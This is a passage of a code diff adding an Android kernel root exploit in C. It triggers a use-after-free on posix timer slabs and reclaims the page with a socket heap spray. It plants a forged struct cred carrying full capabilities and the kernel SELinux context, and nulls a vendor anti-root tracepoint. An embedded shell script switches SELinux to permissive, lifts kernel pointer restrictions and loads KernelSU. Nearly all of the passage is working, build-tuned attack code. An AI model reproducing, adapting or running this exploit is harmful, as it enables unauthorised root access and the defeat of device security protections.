+    execve("/proc/self/exe", argv, envp);
+    _exit(123);
+}
+
+static void run_target(void)
+{
+    pthread_t th;
+    sigset_t set;
+    atomic_store(&g_target_tgid, (int)getpid());
+    pin(2);
+    if (prepare_fragmented_range())
+        _exit(110);
+    for (int i = 0; i < LOCKERS; i++)
+        if (spawn_vm_helper(locker_fn) < 0)
+            _exit(111);
+    if (spawn_vm_helper(killer_fn) < 0)
+        _exit(112);
+    sigemptyset(&set);
+    sigaddset(&set, SIGRTMIN);
+    pthread_sigmask(SIG_BLOCK, &set, NULL);
+    if (pthread_create(&th, NULL, exec_thread, NULL))
+        _exit(114);
+    for (;;)
+        sched_yield();
+}
+
+static int wait_zombie(pid_t pid, siginfo_t *si)
+{
+    struct timespec pause = {.tv_nsec = 200000};
+    for (int i = 0; i < 50000; i++)
+    {
+        memset(si, 0, sizeof(*si));
+        if (waitid(P_PID, (id_t)pid, si, WEXITED | WNOHANG | WNOWAIT))
+            return -1;
+        if (si->si_pid == pid)
+            return 0;
+        nanosleep(&pause, NULL);
+    }
+    return -1;
+}
+
+static long now_ms(void)
+{
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (long)ts.tv_sec * 1000 + ts.tv_nsec / 1000000;
+}
+
+static void park_forever(const char *why)
+{
+    /* Two different situations, deliberately handled differently.
+     *
+     *  - Nothing held (g_held == 0): the run failed before anything leaked a
+     *    stale timer node.  Nothing is owed to the kernel, so exit and let the
+     *    caller retry.
+     *  - A plant held (g_held > 0): the UAF won but the spray never reclaimed
+     *    the page, so an unreaped zombie owns a stale node.  The parent must
+     *    stay alive here.  Exiting reparents the zombie to init, which reaps
+     *    it and runs the cleanup path this kernel can turn into a panic --
+     *    exactly the reason the original code paused instead of returning.
+     *
+     * T28_NO_HOLD=1 restores the old "just exit" behaviour for automation
+     * that would rather gamble than sit on a zombie. */
+    if (g_held && !getenv("T28_NO_HOLD"))
+    {
+        logf("[!] %s -- holding zombie; reboot before rerun "
+             "(T28_NO_HOLD=1 to exit anyway)\n", why);
+        fflush(stdout);
+        for (;;)
+            pause();
+    }
+    logf("[!] %s -- exiting (failed attempt; %s)\n", why,
+         g_held ? "reboot before rerun" : "safe to retry");
+    fflush(stdout);
+    _exit(1);
+}
+
+/*
+ * Stale timer node layout inside the reclaimed order-1 page.
+ *   zero: parent=0 -> rb_erase writes 0 to target.
+ *   fake: parent=node -> rb_erase writes node to target (task->cred); the
+ *         fake cred fields are overlaid at the same offset by run_plant.
+ */
+static void build_payload(unsigned char *buf, size_t off,
+                          unsigned long long parent, unsigned long long target)
+{
+    memset(buf, 0, SOCKBUF);
+    *(unsigned long long *)(buf + off + 0x00) = parent;
+    *(unsigned long long *)(buf + off + 0x10) = target;
+}
+
+/* Reads back /sys/fs/selinux/enforce (1 = Enforcing, 0 = Permissive) so the
+ * log records whether the byte-level write above actually landed.  A wrong
+ * offset here is otherwise indistinguishable from a missed plant. */
+static const char *getenforce_now(void)
+{
+    static char buf[8];
+    int fd = open("/sys/fs/selinux/enforce", O_RDONLY);
+
+    buf[0] = '?';
+    buf[1] = '\0';
+    if (fd < 0)
+        return buf;
+    if (read(fd, buf, 1) != 1)
+        buf[0] = '?';
+    buf[1] = '\0';
+    close(fd);
+    return buf[0] == '0' ? "Permissive" : buf[0] == '1' ? "Enforcing" : "?";
+}
+
+static int write_ksu_script(void)
+{
+    static const char script[] =
+        "#!/system/bin/sh\n"
+        "exec 2>&1\n"
+        "echo '[ksu] flow=ghostlock-init'\n"
+        "print_state() {\n"
+        "  echo \"[ksu] $1 uid=$(id -u) seccomp=$(awk '/^Seccomp:/{print $2}' /proc/self/status) selinux=$(getenforce)\"\n"
+        "}\n"
+        "print_state before-ksud\n"
+        "echo '[ksu] id: '$(id 2>/dev/null)\n"
+        "echo '[ksu] ctx: '$(id -Z 2>/dev/null)\n"
+        "grep -E '^(Uid|Gid|Groups|CapInh|CapPrm|CapEff|CapBnd|CapAmb|Seccomp|NoNewPrivs)' /proc/self/status\n"
+        "grep -E '^Cap' /proc/self/status\n"
+        "PKG=me.weishu.kernelsu\n"
+        "APK=$(pm path \"$PKG\" 2>/dev/null | head -1 | cut -d: -f2)\n"
+        "KSUD=''\n"
+        "if [ -n \"$APK\" ]; then "
+        "KSUD=\"$(dirname \"$APK\")/lib/arm64/libksud.so\"; fi\n"
+        "[ -x \"$KSUD\" ] || KSUD=$(find /data/app -path "
+        "'*/me.weishu.kernelsu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
+        "[ -x \"$KSUD\" ] || KSUD=/data/adb/ksu/bin/ksud\n"
+        "if [ ! -f \"$KSUD\" ] && [ ! -x \"$KSUD\" ]; then echo '[ksu] ksud missing'; exit 1; fi\n"
+        "# Copy ksud to /data/local/tmp so it is always executable\n"
+        "# (/data/app may be mounted noexec on some devices).\n"
+        "KSUD_TMP=/data/local/tmp/ksud_run\n"
+        "cp -f \"$KSUD\" \"$KSUD_TMP\" 2>/dev/null\n"
+        "chmod 755 \"$KSUD_TMP\" 2>/dev/null\n"
+        "if [ -x \"$KSUD_TMP\" ]; then KSUD=\"$KSUD_TMP\"; fi\n"
+        "echo \"[ksu] ksud=$KSUD version=$($KSUD --version 2>&1 | head -1)\"\n"
+        "# KernelSU may already be resident from an earlier chain in this boot.\n"
+        "# late-load would then fail on the duplicate module, and that failure\n"
+        "# says nothing about this exploit -- skip straight to the state print.\n"
+        "if grep -q '^kernelsu ' /proc/modules 2>/dev/null; then\n"
+        "  echo '[ksu] kernelsu already resident; skipping late-load'\n"
+        "  KSU_RC=0\n"
+        "else\n"
+        "# Derive the KMI from the running kernel instead of hardcoding it:\n"
+        "#   uname -r -> <major>.<minor>.<rest>-android<N>-...  =>  android<N>-<major>.<minor>\n"
+        "# late-load's --kmi names the module ABI, and a wrong one loads a ko\n"
+        "# that refuses to resolve symbols against this image.\n"
+        "KMI=\"$(uname -r | grep -o 'android[0-9]*' | head -1)-$(uname -r | cut -d. -f1-2)\"\n"
+        "# Pre-clean bin assets while SELinux is still Permissive.\n"
+        "# The daemon will re-extract them; leftover files with wrong\n"
+        "# labels cause EACCES after Enforcing is restored.\n"
+        "rm -f /data/adb/ksu/bin/busybox /data/adb/ksu/bin/bootctl 2>/dev/null\n"
+        "rm -f /data/adb/ksu/bin/resetprop 2>/dev/null\n"
+        "mkdir -p /data/adb/ksu/bin\n"
+        "echo \"[ksu] late-load kmi=$KMI\"\n"
+        "\"$KSUD\" late-load --kmi \"$KMI\" --allow-shell "
+        "--package-name \"$PKG\"\n"
+        "KSU_RC=$?\n"
+        "fi\n"
+        "echo \"[ksu] late-load rc=$KSU_RC\"\n"
+        "print_state after-ksud\n"
+        "i=0\n"
+        "while [ $i -lt 50 ]; do\n"
+        "  grep -q '^kernelsu ' /proc/modules && break\n"
+        "  i=$((i+1)); sleep 0.1\n"
+        "done\n"
+        "if grep -q '^kernelsu ' /proc/modules; then echo KSU_LOADED; "
+        "else echo KSU_MISSING; fi\n"
+        "print_state after-module\n"
+        "echo '[ksu] ---- debug info begin ----'\n"
+        "\"$KSUD\" debug info 2>&1\n"
+        "echo \"[ksu] debug info rc=$?\"\n"
+        "echo 0 > /proc/sys/kernel/dmesg_restrict 2>/dev/null\n"
+        "echo 0 > /proc/sys/kernel/kptr_restrict 2>/dev/null\n"
+        "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
+        "KSU_INIT_RC=0\n"
+        "INIT_LOG=/data/local/tmp/ksud-init.log\n"
+        "# ksud late-load daemonises; its background process may have\n"
+        "# already called setenforce(true) from init.c.  Force permissive\n"
+        "# before any -x test so /data/adb/ksud is accessible.\n"
+        "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
+        "# Wait up to 3s for the daemon to finish install() -> /data/adb/ksud.\n"
+        "i=0; while [ $i -lt 30 ] && [ ! -f /data/adb/ksud ]; do "
+        "i=$((i+1)); sleep 0.1; done\n"
+        "chmod 755 /data/adb/ksud 2>/dev/null\n"
+        "if [ -x /data/adb/ksud ]; then\n"
+        "  KSUD=/data/adb/ksud\n"
+        "elif [ -x \"$KSUD_TMP\" ]; then\n"
+        "  KSUD=\"$KSUD_TMP\"\n"
+        "fi\n"
+        "echo \"[ksu] init ksud resolved to $KSUD\"\n"
+        "echo '[ksu] init setup begin'\n"
+        "# Fail closed if the stage log cannot be created.  Every result below is\n"
+        "# written into this file, and the redirection on the block is silent, so\n"
+        "# an unusable INIT_LOG would otherwise look like a clean empty run.\n"
+        "if ! ( : >\"$INIT_LOG\" ) 2>/dev/null; then\n"
+        "  echo '[ksu] cannot create init log; stage fails closed'\n"
+        "  KSU_INIT_RC=1\n"
+        "fi\n"
+        "{\n"
+        "  echo __INIT_BEGIN__\n"
+        "  mkdir -p /data/adb/ksu/bin\n"
+        "  # Wait for ksud daemon to finish (restorecon, ensure_binaries, etc.)\n"
+        "  # so the init stages see correctly-labelled files and skip re-extraction.\n"
+        "  i=0; while [ $i -lt 300 ] && pgrep -f ksud_run >/dev/null 2>&1; do "
+        "i=$((i+1)); sleep 0.1; done\n"
+        "  echo \"[ksu] daemon wait: ${i}x0.1s\"\n"
+        "  echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
+        "  echo \"[ksu] init ksud=$KSUD\"\n"
+        "  # In late-load mode the kernel skips post-fs-data / boot-completed\n"
+        "  # events (dispatch.c: ksu_late_loaded), and the daemon already ran\n"
+        "  # ensure_binaries, restorecon, sepolicy, and module scripts.\n"
+        "  # Just verify the daemon left a working ksud and the module is live.\n"
+        "  if grep -q '^kernelsu ' /proc/modules 2>/dev/null; then\n"
+        "    echo '[ksu] late-load daemon completed; skipping redundant init stages'\n"
+        "  else\n"
+        "    echo \"[ksu] ksud not executable or module not loaded; ksud=$KSUD\"\n"
+        "    KSU_INIT_RC=1\n"
+        "  fi\n"
+        "  if [ $KSU_INIT_RC -eq 0 ]; then\n"
+        "    echo '[ksu] init stages complete'\n"
+        "    echo __INIT_DONE__\n"
+        "  else\n"
+        "    echo __INIT_FAILED__\n"
+        "  fi\n"
+        "} >>\"$INIT_LOG\" 2>&1\n"
+        "# The parent watches this file to decide whether the handoff is\n"
+        "# complete.  __INIT_DONE__ is only written when every stage returned 0.\n"
+        "# 644, not 666: the root worker's umask may leave it 0600, and the\n"
+        "# parent (uid 2000) has to read it -- but there is no reason to make a\n"
+        "# root-written log world-writable.\n"
+        "chmod 644 \"$INIT_LOG\" 2>/dev/null\n"
+        "cat \"$INIT_LOG\" 2>&1\n"
+        "# ---- NO manager launch here -----------------------------------------\n"
+        "# Do not `am start` the manager from this script.  This runs before the\n"
+        "# parent has confirmed that the driver is up and configured; a manager\n"
+        "# started now caches a dead driver fd (libksud opens it once and keeps\n"
+        "# it), which is exactly the 'manager opens, shows jailbreak mode, then\n"
+        "# closes itself' symptom.  The parent owns the manager lifecycle: it\n"
+        "# waits for `kernelsu` to become resident and only then does one\n"
+        "# force-stop + start.  Leave the app alone here.\n"
+        "KSU_FINAL_ENFORCE=$(getenforce)\n"
+        "echo \"[ksu] enforce=$KSU_FINAL_ENFORCE after init stages\"\n"
+        "# Success is the module being resident and the init stages returning 0.\n"
+        "# SELinux state is NOT part of it: ksud restores Enforcing on its own\n"
+        "# once the driver is up (and that is the healthy end state -- the\n"
+        "# framework only works with policy enforced).  Requiring Permissive\n"
+        "# here flagged a perfectly good handoff as incomplete.\n"
+        "if [ $KSU_INIT_RC -eq 0 ]; then\n"
+        "  echo '[ksu] stage complete'\n"
+        "else\n"
+        "  echo '[ksu] stage incomplete: init stage failed'\n"
+        "fi\n";
+    static const char diag_script[] =
+        "#!/system/bin/sh\n"
+        "exec 2>&1\n"
+        "echo \"[diag] uid=$(id -u) selinux=$(getenforce)\"\n"
+        "echo \"[diag] ctx=$(cat /proc/self/attr/current 2>&1)\"\n"
+        "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
+        "echo '--- around selinux_state ---'\n"
+        "grep -B6 -A6 ' selinux_state$' /proc/kallsyms\n"
+        "echo '--- lsm blob sizes ---'\n"
+        "grep -E ' (landlock_blob_sizes|selinux_blob_sizes|safesetid_blob_sizes|bpf_lsm_blob_sizes)$' /proc/kallsyms\n"
+        "echo '[diag] done'\n";
+    int fd = open("/data/local/tmp/ksu_stage.sh",
+                  O_WRONLY | O_CREAT | O_TRUNC, 0755);
+
+    if (fd < 0)
+    {
+        logf("[-] create ksu_stage.sh failed errno=%d\n", errno);
+        return -1;
+    }
+    const char *body = g_diag ? diag_script : script;
+    size_t total = g_diag ? sizeof(diag_script) - 1 : sizeof(script) - 1;
+    size_t done = 0;
+
+    while (done < total)
+    {
+        ssize_t n = write(fd, body + done, total - done);
+        if (n < 0 && errno == EINTR)
+            continue;
+        if (n <= 0)
+            break;
+        done += (size_t)n;
+    }
+    int sync_rc = fsync(fd);
+    int sync_errno = sync_rc ? errno : 0;
+    int close_rc = close(fd);
+    int chmod_rc = chmod("/data/local/tmp/ksu_stage.sh", 0755);
+    int chmod_errno = chmod_rc ? errno : 0;
+
+    logf("[ksu] stage script bytes=%zu/%zu fsync=%d close=%d chmod=%d\n",
+         done, total, sync_rc, close_rc, chmod_rc);
+
+    /* A truncated or non-executable script must not be handed to the root
+     * child: it would run a prefix of the handoff and report a confusing
+     * stage failure much later, after the driver is already loaded. */
+    if (done != total || sync_rc != 0 || chmod_rc != 0)
+    {
+        logf("[-] stage script unusable (done=%zu/%zu fsync_errno=%d "
+             "chmod_errno=%d)\n",
+             done, total, sync_errno, chmod_errno);
+        return -1;
+    }
+    return 0;
+}
+
+__attribute__((unused)) static int read_panic_on_warn(void)
+{
+    FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
+    int value = -1;
+
+    if (f)
+    {
+        if (fscanf(f, "%d", &value) != 1)
+            value = -1;
+        fclose(f);
+    }
+    logf("[ksu] panic_on_warn=%d\n", value);
+    return value;
+}
+
+struct plant_res
+{
+    unsigned long long A;
+    int ok;
+    int retry;
+};
+
+static void run_plant(unsigned long long target, int tag, int mode,
+                      struct plant_res *res, unsigned char *raw);
+
+static int stage_write_retry(unsigned long long target, int mode,
+                              const char *what, unsigned char *raw,
+                              int max_attempts, struct plant_res *out)
+{
+    struct plant_res r;
+    int retryable = 1;
+
+    for (int attempt = 1; attempt <= max_attempts; attempt++)
+    {
+        memset(&r, 0, sizeof(r));
+        logf("[+] stage %s attempt=%d/%d\n", what, attempt, max_attempts);
+        run_plant(target, 1, mode, &r, raw);
+        if (r.ok)
+        {
+            if (out)
+                *out = r;
+            return 0;
+        }
+        if (!r.retry)
+            retryable = 0;
+        logf("[-] stage %s miss; retrying\n", what);
+    }
+    /* 0=success, 1=all misses were exec-succeeded retryable cases,
+     * -1=a target/zombie is held or an invariant failed. */
+    return retryable ? 1 : -1;
+}
+
+__attribute__((unused)) static int stage_write(unsigned long long target, int mode,
+                       const char *what, unsigned char *raw,
+                       struct plant_res *out)
+{
+    struct plant_res r;
+
+    for (int attempt = 1; attempt <= 3; attempt++)
+    {
+        memset(&r, 0, sizeof(r));
+        logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
+             mode == 2 ? "fake" : "zero", attempt);
+        run_plant(target, 1, mode, &r, raw);
+        if (r.ok)
+        {
+            if (out)
+                *out = r;
+            return 0;
+        }
+        if (!r.retry)
+        {
+            logf("[-] stage %s failed\n", what);
+            return -1;
+        }
+    }
+    logf("[-] stage %s exhausted retries\n", what);
+    return -1;
+}
+
+/*
+ * Anti-root guard neutralisation.
+ * Clears __tracepoint_sys_exit.funcs so no sys_exit callback can kill the
+ * root child or later KernelSU helpers.
+ *
+ * The original code also cleared two task fields.  The PoC guessed that vivo
+ * tags a task at `task+0x28` ("VR_TAG_B") and zeroed that word plus the whole
+ * `thread_info.flags` word.  Neither write is supported by anything in the
+ * image, and both are destructive:
+ *
+ *   - On a 6.6.89 build `task+0x28` is `thread_info.cpu` (BTF: flags@0x00,
+ *     ttbr0@0x08, union@0x10, scs_base@0x18, scs_sp@0x20, cpu@0x28), so a zero
+ *     write there corrupts the recorded CPU of a live task.  6.1 may differ,
+ *     but nothing establishes that vivo tagged that word on 6.1 either.
+ *   - A zero write to `thread_info.flags`@0x00 clears every TIF_* bit at once.
+ *
+ * The chain does not need either write.  vr.ko hooks android_rvh_commit_creds
+ * to tag any task that acquires min(uid,euid,suid,fsuid)==0 and kills it from
+ * its sys_exit probe.  The 98260 credential switch happens on a kworker, so
+ * the module load itself is exempt; what dies is the *userspace* root child
+ * that later forks.  One NULL store to __tracepoint_sys_exit.funcs disables
+ * every sys_exit probe for the rest of this boot, without touching any task
+ * field.  Doing only this was verified end-to-end on a 6.6.89 build; the
+ * two extra writes were not verified on any build.
+ *
+ * Fail-closed caveat: 98260 gives us an arbitrary *write*, not a read, so unlike
+ * the LKM we cannot read back tp->name to confirm the layout before writing. The
+ * TP_FUNCS_OFF choice is therefore verified offline only -- twice, from BTF and
+ * from the Image itself (the qword at +0x00 resolves to the literal string
+ * "sys_exit", and the funcs slot is the only NULL callback).  Re-derive it per
+ * build: the member list grows between releases (6.6 inserted `probestub` before
+ * `regfunc`, moving funcs from +0x40 to +0x48).  A wrong offset here would
+ * corrupt an unrelated kernel pointer, so this is the one place in the chain
+ * where an offset error is not merely "the plant missed".
+ */
+static int defeat_vr(unsigned long long task, unsigned char *raw)
+{
+    (void)task;
+    (void)raw;
+
+    if (!g_slide)
+    {
+        logf("[-] vr: no KASLR slide for sys_exit.funcs\n");
+        return -1;
+    }
+    logf("[+] vr: nulling __tracepoint_sys_exit.funcs\n");
+    g_rel_mode = 1;
+    g_rel_static = TP_STATIC;
+    g_rel_off = TP_FUNCS_OFF;
+    if (stage_write_retry(0, 0, "vr_sys_exit_funcs", raw, 3, NULL))
+    {
+        logf("[-] vr: sys_exit.funcs write failed\n");
+        g_rel_mode = 0;
+        return -1;
+    }
+    g_rel_mode = 0;
+    logf("[+] vr: sys_exit probe list neutralized\n");
+    return 0;
+}
+
+
+#define SPRAY_THREADS 8
+#define SPRAY_SOCKS 3072
+#define SPRAY_PRE 2000
+#define SPRAY_POST 10000
+static _Atomic int g_burst, g_burst2, g_stop_spray;
+static int g_pool[SPRAY_SOCKS][2];
+static int g_pool_n;
+static int g_rawfd[8] = {-1, -1, -1, -1, -1, -1, -1, -1};
+static _Atomic int g_spray_tids[SPRAY_THREADS];
+
+struct spray_arg
+{
+    unsigned char *payload;
+    int sock_first, sock_count, cpu, idx;
+};
+
+static void ensure_pool(void)
+{
+    int snd = 16 << 20;
+
+    if (g_pool_n)
+        return;
+    for (int i = 0; i < SPRAY_SOCKS; i++)
+    {
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, g_pool[i]))
+            break;
+        setsockopt(g_pool[i][0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+        setsockopt(g_pool[i][1], SOL_SOCKET, SO_RCVBUF, &snd, sizeof(snd));
+        g_pool_n++;
+    }
+    if (!g_pool_n)
+        park_forever("no spray sockets");
+}
+
+static void ensure_raw(void)
+{
+    for (int cpu = 0; cpu < 8; cpu++)
+    {
+        char path[128];
+
+        if (g_rawfd[cpu] >= 0)
+            continue;
+        snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe_raw", cpu);
+        g_rawfd[cpu] = open(path, O_RDONLY | O_NONBLOCK);
+    }
+}
+
+static long read_fd(int fd, unsigned char *buf, size_t cap)
+{
+    size_t tot = 0;
+
+    if (fd < 0)
+        return 0;
+    while (tot < cap)
+    {
+        ssize_t r = read(fd, buf + tot, cap - tot);
+
+        if (r <= 0)
+            break;
+        tot += (size_t)r;
+    }
+    return (long)tot;
+}
+
+/*
+ * A page_alloc for the victim pfn is only a hit if one of our spray threads
+ * performed it.  A system allocation can take the freed page first; reaping
+ * that node would treat the system page contents as an rb_node and panic.
+ */
+static int scan_page_alloc_ours(const unsigned char *b, size_t n,
+                                unsigned long long pfn)
+{
+    for (size_t i = 16; i + 12 <= n; i += 4)
+    {
+        int pid;
+
+        if (u64(b, i) != pfn || (int)u32(b, i + 8) != 1)
+            continue;
+        if ((u32(b, i - 8) & 0xffff) != g_t_page_alloc)
+            continue;
+        pid = (int)u32(b, i - 4);
+        for (int j = 0; j < SPRAY_THREADS; j++)
+            if (pid == atomic_load(&g_spray_tids[j]))
+                return 1;
+    }
+    return 0;
+}
+
+static void *spray_thread(void *x)
+{
+    struct spray_arg *a = x;
+    int w = 0;
+
+    atomic_store(&g_spray_tids[a->idx], (int)syscall(SYS_gettid));
+    pin(a->cpu);
+    while (!atomic_load(&g_burst) && !atomic_load(&g_stop_spray))
+        sched_yield();
+    /* Phase 1 runs before the target execs; it catches an early free. */
+    while (!atomic_load(&g_stop_spray) && w < SPRAY_PRE)
+    {
+        int k = a->sock_first + (w % a->sock_count);
+
+        (void)send(g_pool[k][0], a->payload, SOCKBUF, MSG_DONTWAIT);
+        w++;
+        if ((w & 0x1f) == 0)
+            usleep(100);
+    }
+    /* Phase 2 is released when the parent sees the victim page free. */
+    while (!atomic_load(&g_burst2) && !atomic_load(&g_stop_spray))
+        sched_yield();
+    while (!atomic_load(&g_stop_spray) && w < SPRAY_PRE + SPRAY_POST)
+    {
+        int k = a->sock_first + (w % a->sock_count);
+
+        (void)send(g_pool[k][0], a->payload, SOCKBUF, MSG_DONTWAIT);
+        w++;
+        if ((w & 0x1f) == 0)
+            usleep(20);
+    }
+    return NULL;
+}
+
+/* T and its VM helpers live in a private process group. PDEATHSIG is wrong
+ * here: the creating thread can die during execve while the helpers must keep
+ * racing. The controller cleans the whole group only after T reaches a terminal
+ * plant state. */
+static void kill_target_group(pid_t target)
+{
+    if (target > 0)
+        (void)!kill(-target, SIGKILL);
+}
+static void run_plant(unsigned long long target, int tag, int mode,
+                      struct plant_res *res, unsigned char *raw)
+{
+    unsigned long long ptrs[NTIMERS];
+    unsigned long long pfn = 0, slab_pfn = 0;
+    unsigned char *payload = NULL;
+    pthread_t th[SPRAY_THREADS];
+    struct spray_arg args[SPRAY_THREADS];
+    int ready_p[2], ack_p[2], tid_p[2], timer_go[2];
+    memset(res, 0, sizeof(*res));
+    if (pipe(ready_p) || pipe(ack_p) || pipe(tid_p) || pipe(timer_go))
+    {
+        logf("[-] plant%d pipe failed\n", tag);
+        return;
+    }
+    pid_t T = fork();
+    if (T < 0)
+    {
+        logf("[-] plant%d fork failed\n", tag);
+        return;
+    }
+    if (T == 0)
+    {
+        if (setpgid(0, 0))
+            _exit(116);
+        close(ready_p[0]);
+        close(ack_p[1]);
+        close(tid_p[0]);
+        close(timer_go[1]);
+        g_ready_w = ready_p[1];
+        g_ack_r = ack_p[0];
+        g_tid_w = tid_p[1];
+        g_timer_go_r = timer_go[0];
+        run_target();
+        _exit(115);
+    }
+    close(ready_p[1]);
+    close(ack_p[0]);
+    close(tid_p[1]);
+    close(timer_go[0]);
+    g_timer_go_w = timer_go[1];
+    char ch;
+    if (read(ready_p[0], &ch, 1) != 1)
+    {
+        logf("[-] plant%d trigger never ready\n", tag);
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        kill_target_group(T);
+        return;
+    }
+    trace_start();
+    if (write(ack_p[1], "A", 1) != 1)
+        logf("[-] ack failed\n");
+    int etid = 0;
+    if (read(tid_p[0], &etid, sizeof(etid)) != sizeof(etid))
+        logf("[-] exec tid not received\n");
+
+    /*
+     * The exec thread is paused after creating its 4096 timers.  Capture V,
+     * the slab pfn and the linear-map base now, before the exec/free, so the
+     * spray is already running when the victim slab returns to the buddy.
+     */
+    long n = read_cpu(g_cpu, raw, 48u << 20);
+    unsigned long long kept[NTIMERS];
+    unsigned long long V = 0, site0 = 0;
+    unsigned long long vslab;
+    int nrec, nkeep = 0, slab_own = 0, free_seen = 0;
+    /* active-object count of posix_timers_cache taken before the victim's
+     * timers are released; drives the PCP reclaim path. */
+    long slab_base = -1;
+
+    nrec = n > 0 ? scan_timer_allocs(raw, (size_t)n, etid, ptrs, NTIMERS,
+                                     &site0)
+                 : 0;
+    if (!nrec || !site0)
+    {
+        trace_stop();
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        kill_target_group(T);
+        logf("[-] plant%d victim not captured (recs=%d)\n", tag, nrec);
+        return;
+    }
+    {
+        int ns = 0, np = 0;
+        unsigned long long base;
+
+        base = plant_base(raw, (size_t)n, etid, ptrs, nrec, &ns, &np);
+        if (!base)
+            base = g_base;
+        if (!base || base < 0xffffff0000000000ULL ||
+            base > 0xffffffc000000000ULL)
+        {
+            trace_stop();
+            kill(T, SIGKILL);
+            waitpid(T, NULL, 0);
+            kill_target_group(T);
+            logf("[-] plant%d bad base=%#llx ns=%d np=%d recs=%d\n",
+                 tag, base, ns, np, nrec);
+            return;
+        }
+        g_base = base;
+        /*
+         * The linear map is [base, 0xffffffc000000000) on this VA layout;
+         * physical RAM is sparse and extends well past 16 GiB, so do not
+         * bound by RAM size.  A pointer outside this window is a stale
+         * kmem record or a mis-scanned site collision and must not shift
+         * the victim index.
+         */
+        for (int i = 0; i < nrec; i++)
+            if (ptrs[i] >= base && ptrs[i] < 0xffffffc000000000ULL)
+                kept[nkeep++] = ptrs[i];
+        logf("[+] plant%d base=%#llx slabs=%d pfns=%d recs=%d kept=%d\n",
+             tag, base, ns, np, nrec, nkeep);
+    }
+    if (nkeep <= VICTIM_IDX)
+    {
+        trace_stop();
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        kill_target_group(T);
+        logf("[-] plant%d victim index missing (kept=%d)\n", tag, nkeep);
+        return;
+    }
+    V = kept[VICTIM_IDX];
+    vslab = V & ~0x1fffULL;
+    for (int i = 0; i < nkeep; i++)
+        if ((kept[i] & ~0x1fffULL) == vslab)
+            slab_own++;
+    pfn = (V - g_base) >> 12;
+    slab_pfn = pfn & ~1ULL;
+    g_slide = site0 - (g_timer_site_kind ? STATIC_TIMER_SITE_2 : STATIC_TIMER_SITE);
+    if (g_rel_mode)
+        target = g_rel_static + g_slide + g_rel_off;
+
+    {
+        size_t off = (size_t)((V & 0x1fff) + 0x78);
+
+        payload = malloc(SOCKBUF);
+        if (!payload)
+        {
+            kill(T, SIGKILL);
+            waitpid(T, NULL, 0);
+            kill_target_group(T);
+            return;
+        }
+        if (mode == 2)
+        {
+            unsigned long long page = V & ~0x1fffULL;
+            unsigned long long *c = (unsigned long long *)(payload + off);
+            size_t blob = 0, cand[] = {0x1f00, 0x1000, 0x1800, 0x800,
+                                       0x100, 0x0};
+            int fit = 0;
+
+            if (off + CRED_SIZE > 0x2000)
+            {
+                logf("[-] plant%d fake cred spills off=%#zx; retryable\n",
+                     tag, off);
+                kill(T, SIGKILL);
+                waitpid(T, NULL, 0);
+                kill_target_group(T);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                return;
+            }
+            for (size_t i = 0; i < sizeof(cand) / sizeof(cand[0]); i++)
+            {
+                size_t b = cand[i];
+
+                if (b + 0x40 > 0x2000)
+                    continue;
+                if (b + 0x40 <= off || off + CRED_SIZE <= b)
+                {
+                    blob = b;
+                    fit = 1;
+                    break;
+                }
+            }
+            if (!fit)
+            {
+                kill(T, SIGKILL);
+                waitpid(T, NULL, 0);
+                kill_target_group(T);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                return;
+            }
+            build_payload(payload, off, V + 0x78, target);
+            /*
+             * Word grid of this build's struct cred (usage is a 4-byte
+             * atomic_t at 0x0, so uid is at 0x4 and the uid/gid block sits 4
+             * bytes lower than on a 6.6 build):
+             *
+             *   c[0] 0x00  usage(4) | uid(4)
+             *   c[1] 0x08  gid(4)  | suid(4)     <- rb_right, dirtied by erase
+             *   c[2] 0x10  sgid(4) | euid(4)     <- rb_left, holds the target
+             *   c[3] 0x18  egid(4) | fsuid(4)
+             *   c[4] 0x20  fsgid(4)| securebits
+             *   c[5] 0x28  cap_inheritable (rewritten with FULLCAP below)
+             *
+             * build_payload() puts the node address (c[0]) and the write
+             * target (c[2]) there, so uid/egid/fsuid/fsgid/securebits come
+             * out zero on their own, while gid/suid keep the erased value and
+             * sgid/euid keep the target address.  The later fake_uid and
+             * fake_euid zero plants repair exactly those two fields.
+             */
+            c[3] = 0; /* egid/fsuid */
+            c[4] = 0; /* fsgid/securebits */
+            c[5] = 0; /* cap_inheritable, overwritten right below */
+            /* The cap words and the refcounted sub-objects move between
+             * builds; this image keeps them 8-byte aligned at 0x28..0x48.
+             * Writing one word early leaves cap_inheritable invalid and
+             * execve() returns EINVAL before ksud can run, so re-derive these
+             * from BTF for every new build rather than copying them over. */
+            *(unsigned long long *)(payload + off + OFF_CRED_CAP_INH) = FULLCAP;
+            *(unsigned long long *)(payload + off + OFF_CRED_CAP_PERM) = FULLCAP;
+            *(unsigned long long *)(payload + off + OFF_CRED_CAP_EFF) = FULLCAP;
+            *(unsigned long long *)(payload + off + OFF_CRED_CAP_BSET) = FULLCAP;
+            *(unsigned long long *)(payload + off + OFF_CRED_CAP_AMB) = FULLCAP;
+            *(unsigned long long *)(payload + off + OFF_CRED_SECURITY) =
+                page + blob; /* security */
+            *(unsigned long long *)(payload + off + OFF_CRED_USER) =
+                ROOT_USER_STATIC + g_slide;
+            *(unsigned long long *)(payload + off + OFF_CRED_USER_NS) =
+                INIT_USER_NS_STATIC + g_slide;
+            *(unsigned long long *)(payload + off + OFF_CRED_UCOUNTS) =
+                INIT_UCOUNTS_STATIC + g_slide;
+            *(unsigned long long *)(payload + off + OFF_CRED_GROUP_INFO) =
+                INIT_GROUPS_STATIC + g_slide;
+            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF) =
+                SELINUX_SID_KERNEL;
+            *(unsigned int *)(payload + blob + SELINUX_BLOB_OFF + 4) =
+                SELINUX_SID_KERNEL;
